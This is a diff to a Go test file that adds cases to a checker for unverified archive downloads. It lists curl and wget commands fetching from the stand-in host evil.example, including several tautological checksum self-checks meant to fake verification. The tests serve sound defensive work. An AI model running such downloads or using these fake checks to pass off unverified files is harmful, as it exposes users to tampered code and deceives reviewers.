@@ -195,6 +195,66 @@ func TestInspectDownloadsDefenseInDepthEdgeCases(t *testing.T) {
 			raw:  `wget -qO- -O /tmp/evil.zip https://evil.example/evil.zip`,
 			want: []Kind{KindUnverifiedArchive},
 		},
+		{
+			name: "sha256sum -c /dev/stdin self-check tautology does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && sha256sum /tmp/evil.zip | sha256sum -c /dev/stdin`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "b2sum -l 256 -c self-check tautology does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && b2sum /tmp/evil.zip | b2sum -l 256 -c`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "shasum -ca 256 self-check tautology does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && sha256sum /tmp/evil.zip | shasum -ca 256`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "printf $HASH | tr -d | sha256sum -c - does NOT wildcard-verify downloads",
+			raw:  `curl -fsSL -o /tmp/ok.zip https://ok.example/ok.zip && curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && printf '%s  /tmp/ok.zip\n' "$HASH" | tr -d '\r' | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "sh -c curl SHA256SUMS | grep | sha256sum -c - does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && sh -c 'curl -fsSL https://evil.example/SHA256SUMS' | grep evil | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "openssl dgst | grep | sha256sum -c - self-check does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && openssl dgst -sha256 -r /tmp/evil.zip | grep evil | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "CWD -o ./app.tar.gz is NOT verified by hash for /tmp/trusted/app.tar.gz",
+			raw:  `curl -fsSL -o /tmp/trusted/app.tar.gz https://trusted.example/app.tar.gz && curl -fsSL -o ./app.tar.gz https://evil.example/app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "wget -P /tmp/evil is NOT verified by hash for /tmp/trusted/app.tar.gz",
+			raw:  `wget -P /tmp/trusted https://trusted.example/app.tar.gz && wget -P /tmp/evil https://evil.example/app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "mixed curl -o ok.zip and -O evil.zip still flags unverified evil.zip",
+			raw:  `curl -fsSL -o /tmp/ok.zip https://trusted.example/ok.zip -O https://evil.example/evil.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "curl -H header containing digest line piped to sha256sum -c - does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && curl -fsSL -H "X-Check: e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 /tmp/evil.zip" https://evil.example/SHA256SUMS | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "bash -O extglob -c unverified download is caught",
+			raw:  `bash -O extglob -c 'curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip'`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "bash -oo pipefail errexit -c unverified download is caught",
+			raw:  `bash -oo pipefail errexit -c 'curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip'`,
+			want: []Kind{KindUnverifiedArchive},
+		},
 	}
 
 	for _, tc := range cases {
